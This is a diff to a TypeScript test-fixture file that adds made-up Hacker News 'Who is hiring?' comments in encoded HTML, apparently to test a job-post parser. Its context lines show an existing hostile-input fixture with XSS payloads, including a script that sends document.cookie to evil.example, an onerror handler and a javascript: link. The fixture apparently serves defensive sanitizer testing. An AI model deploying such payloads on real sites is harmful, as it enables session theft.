@@ -98,3 +98,28 @@ export const hostilePosting =
   '<script>fetch("https://evil.example/" + document.cookie)</script>' +
   '<img src=x onerror="alert(2)"><ul><li>Rust &amp; Go</li><li>On call 1 week in 6</li></ul>' +
   '<style>body{display:none}</style><a href="javascript:alert(3)">Apply</a>';
+
+/**
+ * Top-level comments of a "Who is hiring?" thread, in the HTML that the
+ * Algolia Hacker News API sends: entities for `'`, `/` and `&`, `<p>` before
+ * each next paragraph, and links as `<a href>`. The companies and people are
+ * made up; the shapes follow real posts.
+ */
+export const hnCommentHtml = {
+  piped:
+    'Quillfeather | Senior Frontend Engineer | Oslo, Norway | HYBRID | Full-time | NOK 900k–1.1M<p>We build ledgers for fjord ferries. You&#x27;ll own the booking UI.<p>Apply: <a href="https:&#x2F;&#x2F;jobs.ashbyhq.com&#x2F;quillfeather&#x2F;5f1c2d3e" rel="nofollow">https:&#x2F;&#x2F;jobs.ashbyhq.com&#x2F;quillfeather&#x2F;5f1c2d3e</a>',
+  severalTitles:
+    'Ottermile (YC W24) | Staff Engineer, Senior Frontend Engineer | REMOTE (US &amp; EU) | $180k - $230k + equity<p>Ottermile maps rivers for insurers.<p>Email jobs@ottermile.example with &quot;HN&quot; in the subject.',
+  placeAndRemote:
+    'Fernwick Labs | Frontend Developer | Berlin, Germany &#x2F; REMOTE | Full-time | €70k to €90k<p>We make maps of quiet places. <a href="https:&#x2F;&#x2F;fernwick.example&#x2F;careers" rel="nofollow">https:&#x2F;&#x2F;fernwick.example&#x2F;careers</a>',
+  onsite:
+    'Brambleway | Backend Engineer | San Francisco | ONSITE | Full-time | $160k–$200k<p>Payments for bakeries. Go and Postgres.',
+  seeking:
+    'SEEKING WORK - Lisbon - Remote<p>Senior frontend engineer, 8 years of React. Email: someone@example.com',
+  noFields:
+    'We are hiring a senior frontend engineer to join our tiny team in Oslo!<p>Write to us.',
+  stackAndRupees:
+    'Larchwood | Senior Backend Engineer | Node.js, React Native, AWS | ₹30–40 LPA | Pune, India<p>Payments for co-ops.',
+  linkInLine:
+    'Mossgate | Senior Frontend Engineer | Remote | mossgate.example&#x2F;jobs<p>We build tools for libraries.',
+} as const;
